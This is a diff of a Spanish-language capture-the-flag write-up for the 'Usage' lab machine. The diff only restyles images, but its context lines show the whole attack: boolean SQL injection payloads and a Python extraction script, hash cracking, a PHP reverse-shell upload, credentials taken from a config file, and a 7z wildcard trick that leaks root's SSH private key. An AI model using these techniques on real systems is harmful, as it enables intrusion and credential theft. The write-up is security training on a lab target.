@@ -66,7 +66,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -247,9 +247,9 @@
 </span></span></code></pre></div><p>Para obtener mayor información acerca de los servicios y versiones, realizamos el siguiente escaneo</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p22,80 -sCV 10.129.5.224 -oN portServices
 </span></span></code></pre></div><p>Teniendo los siguientes resultados, viendo un redirect hacia <code>usage.htb</code></p>
-<img alt="Captura de Usage Machine: Enumeración Nmap" width="672" height="162" decoding="async" src="/images/Pasted image 20260126210320.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Enumeración Nmap" width="672" height="162" decoding="async" src="/images/Pasted image 20260126210320.png">
 <p>añadimos el dominio en nuestro <code>/etc/hosts</code></p>
-<img alt="Captura de Usage Machine: Enumeración Nmap" width="358" height="74" loading="lazy" decoding="async" src="/images/Pasted image 20260126210411.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Enumeración Nmap" width="358" height="74" loading="lazy" decoding="async" src="/images/Pasted image 20260126210411.png">
 <h1 id="enumeración-servicio-http">
   Enumeración servicio HTTP
   <a class="heading-link" href="#enumeraci%c3%b3n-servicio-http">
@@ -258,11 +258,11 @@
   </a>
 </h1>
 <p>Vemos la página principal, que tiene un <code>login</code>, <code>register</code>,<code>reset password</code> y <code>admin</code></p>
-<img alt="Captura de Usage Machine: Enumeración servicio HTTP" width="1246" height="412" loading="lazy" decoding="async" src="/images/Pasted image 20260126210830.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Enumeración servicio HTTP" width="1246" height="412" loading="lazy" decoding="async" src="/images/Pasted image 20260126210830.png">
 <p>En el apartado de <code>admin</code>, nos muestra un subdominio que debemos agregar en nuestro <code>/etc/hosts</code></p>
-<img alt="Captura de Usage Machine: Enumeración servicio HTTP" width="351" height="68" loading="lazy" decoding="async" src="/images/Pasted image 20260126210944.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Enumeración servicio HTTP" width="351" height="68" loading="lazy" decoding="async" src="/images/Pasted image 20260126210944.png">
 <p>El subdominio <code>admin.usage.htb</code> nos muestra una página de login, la cual pide usuario y contraseña</p>
-<img alt="Captura de Usage Machine: Enumeración servicio HTTP" width="461" height="332" loading="lazy" decoding="async" src="/images/Pasted image 20260126211031.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Enumeración servicio HTTP" width="461" height="332" loading="lazy" decoding="async" src="/images/Pasted image 20260126211031.png">
 <h1 id="sqli-manual-con-python">
   SQLI manual con Python
   <a class="heading-link" href="#sqli-manual-con-python">
@@ -272,9 +272,9 @@
 </h1>
 <p>Probando entre las diferentes rutas, encontramos que <code>/forget-password</code> es vulnerable a #SQLI</p>
 <p>Vemos que la petición normal nos arroja como respuesta el mensaje <code>Email address does not match in our records!</code></p>
-<img alt="Captura de Usage Machine: SQLI manual con Python" width="1191" height="409" loading="lazy" decoding="async" src="/images/Pasted image 20260128000804.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: SQLI manual con Python" width="1191" height="409" loading="lazy" decoding="async" src="/images/Pasted image 20260128000804.png">
 <p>Si mandamos una comilla en el parámetro <code>email</code>, nos devuelve un código 500 <code>SERVER ERROR</code></p>
-<img alt="Captura de Usage Machine: SQLI manual con Python" width="1082" height="405" loading="lazy" decoding="async" src="/images/Pasted image 20260128000845.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: SQLI manual con Python" width="1082" height="405" loading="lazy" decoding="async" src="/images/Pasted image 20260128000845.png">
 <h2 id="sqli-boolean">
   SQLi Boolean
   <a class="heading-link" href="#sqli-boolean">
@@ -285,11 +285,11 @@
 <p>Ahora probaremos el siguiente payload para ver si es vulnerable a un ataque booleano</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">_token</span><span style="color:#ff7b72;font-weight:bold">=</span>gVqHnJ7IHMmT9KS4Bhja4uTQf7srmPDpg06Jemwc&amp;<span style="color:#79c0ff">email</span><span style="color:#ff7b72;font-weight:bold">=</span>admin%40admin.htb<span style="color:#a5d6ff">&#39; or &#39;</span>1<span style="color:#a5d6ff">&#39;=&#39;</span>1<span style="color:#f85149">&#39;</span>--+-
 </span></span></code></pre></div><p>Teniendo como respuesta que acepta la petición</p>
-<img alt="Captura de Usage Machine: SQLi Boolean" width="581" height="292" loading="lazy" decoding="async" src="/images/Pasted image 20260128001034.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: SQLi Boolean" width="581" height="292" loading="lazy" decoding="async" src="/images/Pasted image 20260128001034.png">
 <p>Ahora mandaremos lo mismo, pero con una igualdad errónea, buscando el mensaje de error</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">_token</span><span style="color:#ff7b72;font-weight:bold">=</span>gVqHnJ7IHMmT9KS4Bhja4uTQf7srmPDpg06Jemwc&amp;<span style="color:#79c0ff">email</span><span style="color:#ff7b72;font-weight:bold">=</span>admin%40admin.htb<span style="color:#a5d6ff">&#39; or &#39;</span>1<span style="color:#a5d6ff">&#39;=&#39;</span>2<span style="color:#f85149">&#39;</span>--+-
 </span></span></code></pre></div><p>y el mensaje de error es el que vimos anteriormente</p>
-<img alt="Captura de Usage Machine: SQLi Boolean" width="630" height="279" loading="lazy" decoding="async" src="/images/Pasted image 20260128001117.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: SQLi Boolean" width="630" height="279" loading="lazy" decoding="async" src="/images/Pasted image 20260128001117.png">
 <p>Teniendo una respuesta diferente cuando la petición es exitosa y cuando no, es una vía potencial para realizar enumeración de la base de datos mediante SQLi Booleana</p>
 <h2 id="obtener-base-de-datos">
   Obtener Base de datos
@@ -303,7 +303,7 @@
 </span></span></code></pre></div><p>El cual nos mostrará el mensaje <code>We have</code>&hellip; cuando encontramos el carácter correcto</p>
 <p>Si probamos si el primer valor de el nombre de la base de datos es <code>a</code>, nos aparece un error, pero si probamos si el primer valor es <code>u</code>, nos devuelve el mensaje exitoso.</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">_token</span><span style="color:#ff7b72;font-weight:bold">=</span>gVqHnJ7IHMmT9KS4Bhja4uTQf7srmPDpg06Jemwc&amp;<span style="color:#79c0ff">email</span><span style="color:#ff7b72;font-weight:bold">=</span>admin%40admin.htb<span style="color:#a5d6ff">&#39; or substring(database(),1,1)=&#39;</span>u<span style="color:#f85149">&#39;</span>--+-
-</span></span></code></pre></div><img alt="Captura de Usage Machine: Obtener Base de datos" width="589" height="346" loading="lazy" decoding="async" src="/images/Pasted image 20260128001529.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Usage Machine: Obtener Base de datos" width="589" height="346" loading="lazy" decoding="async" src="/images/Pasted image 20260128001529.png">
 <p>Por tanto podemos realizar un script en python que itere los valores de posición y el de caracteres.</p>
 <p>Teniendo el siguiente script</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">requests</span>
@@ -381,7 +381,7 @@
 </span></span><span style="display:flex;"><span>         print(box)
 </span></span><span style="display:flex;"><span>         <span style="color:#ff7b72">break</span>
 </span></span></code></pre></div><p>Encontramos muchas tablas, pero la más interesante es la tabla <code>admin_users</code></p>
-<img alt="Captura de Usage Machine: Obtener CSRF" width="1225" height="230" loading="lazy" decoding="async" src="/images/Pasted image 20260128010450.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Obtener CSRF" width="1225" height="230" loading="lazy" decoding="async" src="/images/Pasted image 20260128010450.png">
 <h2 id="obtener-las-columnas">
   Obtener las columnas
   <a class="heading-link" href="#obtener-las-columnas">
@@ -424,7 +424,7 @@
 </span></span><span style="display:flex;"><span>         print(box)
 </span></span><span style="display:flex;"><span>         <span style="color:#ff7b72">break</span>
 </span></span></code></pre></div><p>Encontramos como columnas relevantes <code>username</code> y <code>password</code></p>
-<img alt="Captura de Usage Machine: Obtener CSRF" width="632" height="303" loading="lazy" decoding="async" src="/images/Pasted image 20260128011321.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Obtener CSRF" width="632" height="303" loading="lazy" decoding="async" src="/images/Pasted image 20260128011321.png">
 <h2 id="obtener-valores-de-columnas">
   Obtener valores de columnas
   <a class="heading-link" href="#obtener-valores-de-columnas">
@@ -468,7 +468,7 @@
 </span></span><span style="display:flex;"><span>        print(box)
 </span></span><span style="display:flex;"><span>        <span style="color:#ff7b72">break</span>
 </span></span></code></pre></div><p>Obtenemos el usuario <code>admin</code> y el siguiente hash <code>$2y$10$ohq2kLpBH/ri.P5wR0P3UOmc24Ydvl9DA9H1S6ooOMgH5xVfUPrL2</code></p>
-<img alt="Captura de Usage Machine: Obtener CSRF" width="852" height="320" loading="lazy" decoding="async" src="/images/Pasted image 20260128012953.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Obtener CSRF" width="852" height="320" loading="lazy" decoding="async" src="/images/Pasted image 20260128012953.png">
 <h1 id="crackeando-hash">
   Crackeando hash
   <a class="heading-link" href="#crackeando-hash">
@@ -479,11 +479,11 @@
 <p>El hash obtenido lo guardamos en un archivo llamado <code>hash.txt</code>, y utilizamos <code>john</code> para crackearlo, de la siguiente forma</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>john --wordlist<span style="color:#ff7b72;font-weight:bold">=</span>/usr/share/wordlists/rockyou.txt hash.txt
 </span></span></code></pre></div><p>y obtenemos la contraseña <code>whatever1</code></p>
-<img alt="Captura de Usage Machine: Crackeando hash" width="772" height="199" loading="lazy" decoding="async" src="/images/Pasted image 20260128013359.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Crackeando hash" width="772" height="199" loading="lazy" decoding="async" src="/images/Pasted image 20260128013359.png">
 <p>Ahora probaremos entrar con las credenciales en el subdominio <code>admin.usage.htb</code></p>
-<img alt="Captura de Usage Machine: Crackeando hash" width="510" height="362" loading="lazy" decoding="async" src="/images/Pasted image 20260128013529.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Crackeando hash" width="510" height="362" loading="lazy" decoding="async" src="/images/Pasted image 20260128013529.png">
 <p>y entramos exitosamente como <code>Administrator</code></p>
-<img alt="Captura de Usage Machine: Crackeando hash" width="1882" height="700" loading="lazy" decoding="async" src="/images/Pasted image 20260128013549.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Crackeando hash" width="1882" height="700" loading="lazy" decoding="async" src="/images/Pasted image 20260128013549.png">
 <h1 id="explotando-file-upload">
   Explotando File upload
   <a class="heading-link" href="#explotando-file-upload">
@@ -492,19 +492,19 @@
   </a>
 </h1>
 <p>Si buscamos por vulnerabilidades de <code>laravel 10.18.0</code> encontramos algunas menciones de subida arbitraria de archivos que permiten ejecución de comandos</p>
-<img alt="Captura de Usage Machine: Explotando File upload" width="754" height="303" loading="lazy" decoding="async" src="/images/Pasted image 20260128013750.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="754" height="303" loading="lazy" decoding="async" src="/images/Pasted image 20260128013750.png">
 <p>Viendo la página de <code>laravel</code>, encontramos que podemos subir una imagen como <code>avatar</code></p>
-<img alt="Captura de Usage Machine: Explotando File upload" width="1394" height="313" loading="lazy" decoding="async" src="/images/Pasted image 20260128013927.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="1394" height="313" loading="lazy" decoding="async" src="/images/Pasted image 20260128013927.png">
 <p>Por tanto probamos subir una imagen cualquiera</p>
 <p>y vemos que nos permite subir imágenes, y tenemos la ruta en donde se suben, que es <code>/uploads/images/foto.jpg</code></p>
-<img alt="Captura de Usage Machine: Explotando File upload" width="1273" height="579" loading="lazy" decoding="async" src="/images/Pasted image 20260128014102.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="1273" height="579" loading="lazy" decoding="async" src="/images/Pasted image 20260128014102.png">
 <p>Probaremos interceptar la petición, y enviar un archivo <code>.PHP</code> que nos envíe una <code>reverse shell</code></p>
 <p>Enviamos la petición editando el nombre, poniendo <code>shell.jpg.php</code>, y mandando el contenido de la <code>reverse shell</code> en <code>PHP</code></p>
-<img alt="Captura de Usage Machine: Explotando File upload" width="1256" height="634" loading="lazy" decoding="async" src="/images/Pasted image 20260128014813.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="1256" height="634" loading="lazy" decoding="async" src="/images/Pasted image 20260128014813.png">
 <p>Vemos que nuestro script se subió de manera correcta</p>
-<img alt="Captura de Usage Machine: Explotando File upload" width="658" height="467" loading="lazy" decoding="async" src="/images/Pasted image 20260128014627.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="658" height="467" loading="lazy" decoding="async" src="/images/Pasted image 20260128014627.png">
 <p>Ahora si nos ponemos en escucha con <code>netcat</code>, y vamos hacia la ruta <code>/uploads/images/shell1.jpg.php</code>, obtendremos la consola interactiva</p>
-<img alt="Captura de Usage Machine: Explotando File upload" width="867" height="169" loading="lazy" decoding="async" src="/images/Pasted image 20260128015106.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Explotando File upload" width="867" height="169" loading="lazy" decoding="async" src="/images/Pasted image 20260128015106.png">
 <h1 id="movimiento-lateral">
   Movimiento lateral
   <a class="heading-link" href="#movimiento-lateral">
@@ -513,19 +513,19 @@
   </a>
 </h1>
 <p>Una vez en la máquina víctima, vemos que somos el usuario <code>dash</code></p>
-<img alt="Captura de Usage Machine: Movimiento lateral" width="405" height="89" loading="lazy" decoding="async" src="/images/Pasted image 20260128015204.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="405" height="89" loading="lazy" decoding="async" src="/images/Pasted image 20260128015204.png">
 <p>Además sabemos que existe el usuario <code>xander</code>, ya que tiene directorio en <code>/home</code> y usa <code>bash</code></p>
-<img alt="Captura de Usage Machine: Movimiento lateral" width="395" height="108" loading="lazy" decoding="async" src="/images/Pasted image 20260128015256.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="395" height="108" loading="lazy" decoding="async" src="/images/Pasted image 20260128015256.png">
 <p>Si vamos al <code>home</code> de nuestro usuario actual, encontramos la <code>user.txt</code></p>
-<img alt="Captura de Usage Machine: Movimiento lateral" width="280" height="137" loading="lazy" decoding="async" src="/images/Pasted image 20260128015337.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="280" height="137" loading="lazy" decoding="async" src="/images/Pasted image 20260128015337.png">
 <p>También encontramos un archivo inusual, el archivo <code>.monitrc</code>, el cual tenemos permiso de lectura</p>
-<img alt="Captura de Usage Machine: Movimiento lateral" width="556" height="280" loading="lazy" decoding="async" src="/images/Pasted image 20260128015412.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="556" height="280" loading="lazy" decoding="async" src="/images/Pasted image 20260128015412.png">
 <p>Procedemos a leerlo, y encontramos unas credenciales <code>admin:3nc0d3d_pa$$w0rd</code></p>
-<img alt="Captura de Usage Machine: Movimiento lateral" width="538" height="457" loading="lazy" decoding="async" src="/images/Pasted image 20260128015642.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="538" height="457" loading="lazy" decoding="async" src="/images/Pasted image 20260128015642.png">
 <p>Probamos a utilizar la contraseña, y el usuario <code>xander</code> para conectarnos por <code>SSH</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh xander@usage.htb
 </span></span></code></pre></div><p>y nos conectamos a la máquina víctima como este nuevo usuario</p>
-<img alt="Captura de Usage Machine: Movimiento lateral" width="557" height="551" loading="lazy" decoding="async" src="/images/Pasted image 20260128015806.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Movimiento lateral" width="557" height="551" loading="lazy" decoding="async" src="/images/Pasted image 20260128015806.png">
 <h1 id="escalada-de-privilegios">
   Escalada de privilegios
   <a class="heading-link" href="#escalada-de-privilegios">
@@ -534,17 +534,17 @@
   </a>
 </h1>
 <p>Para escalar privilegios, vemos los permisos de sudoers que tiene este nuevo usuario, y vemos que tiene permiso para ejecutar el binario <code>/usr/bin/usage_management</code> sin la necesidad de proporcionar contraseña</p>
-<img alt="Captura de Usage Machine: Escalada de privilegios" width="1033" height="118" loading="lazy" decoding="async" src="/images/Pasted image 20260128015857.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="1033" height="118" loading="lazy" decoding="async" src="/images/Pasted image 20260128015857.png">
 <p>Si le hacemos un <code>strings</code> al binario, podemos ver algunas cosas que realiza</p>
 <p>Vemos que se mueve hacia la ruta <code>/var/www/html</code>, y posteriormente utiliza <code>7za</code> para comprimir todo lo que se encuentra ahí</p>
-<img alt="Captura de Usage Machine: Escalada de privilegios" width="507" height="536" loading="lazy" decoding="async" src="/images/Pasted image 20260128015958.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="507" height="536" loading="lazy" decoding="async" src="/images/Pasted image 20260128015958.png">
 <p>Buscando por formas de explotar <code>wildcards</code>, encontramos una forma para hacerlo con <code>7z</code></p>
-<img alt="Captura de Usage Machine: Escalada de privilegios" width="839" height="396" loading="lazy" decoding="async" src="/images/Pasted image 20260128020136.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="839" height="396" loading="lazy" decoding="async" src="/images/Pasted image 20260128020136.png">
 <p>Por tanto utilizaremos esto para leer el <code>id_rsa</code> del usuario root, y posteriormente conectarnos por <code>SSH</code> sin proporcionar contraseña</p>
 <p>Crearemos el archivo <code>@id_rsa</code> en el directorio <code>/var/www/html</code>, y generaremos un enlace simbólico hacía  <code>/root/.ssh/id_rsa</code></p>
-<img alt="Captura de Usage Machine: Escalada de privilegios" width="482" height="102" loading="lazy" decoding="async" src="/images/Pasted image 20260128020356.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="482" height="102" loading="lazy" decoding="async" src="/images/Pasted image 20260128020356.png">
 <p>Ahora utilizamos el binario como sudo, y le daremos a la opción 1, obteniendo el <code>id_rsa</code> de root</p>
-<img alt="Captura de Usage Machine: Escalada de privilegios" width="720" height="187" loading="lazy" decoding="async" src="/images/Pasted image 20260128020830.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="720" height="187" loading="lazy" decoding="async" src="/images/Pasted image 20260128020830.png">
 <p>Tratando el output obtenido, tenemos lo siguiente</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>-----BEGIN OPENSSH PRIVATE KEY-----
 </span></span><span style="display:flex;"><span>b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAAAMwAAAAtzc2gtZW
@@ -555,9 +555,9 @@
 </span></span><span style="display:flex;"><span>-----END OPENSSH PRIVATE KEY-----
 </span></span></code></pre></div><p>Lo guardamos en local y le damos el permiso <code>chmod 600 id_rsa</code>, y para conectarnos utilizaremos el siguiente comando</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>root@usage.htb -i id_rsa
-</span></span></code></pre></div><img alt="Captura de Usage Machine: Escalada de privilegios" width="952" height="616" loading="lazy" decoding="async" src="/images/Pasted image 20260128021020.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Usage Machine: Escalada de privilegios" width="952" height="616" loading="lazy" decoding="async" src="/images/Pasted image 20260128021020.png">
 <p>y nos conectamos como <code>root</code>, y obtenemos la <code>root.txt</code></p>
-<img alt="Captura de Usage Machine: Escalada de privilegios" width="444" height="91" loading="lazy" decoding="async" src="/images/Pasted image 20260128021042.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Usage Machine: Escalada de privilegios" width="444" height="91" loading="lazy" decoding="async" src="/images/Pasted image 20260128021042.png">
 
       </div>
 
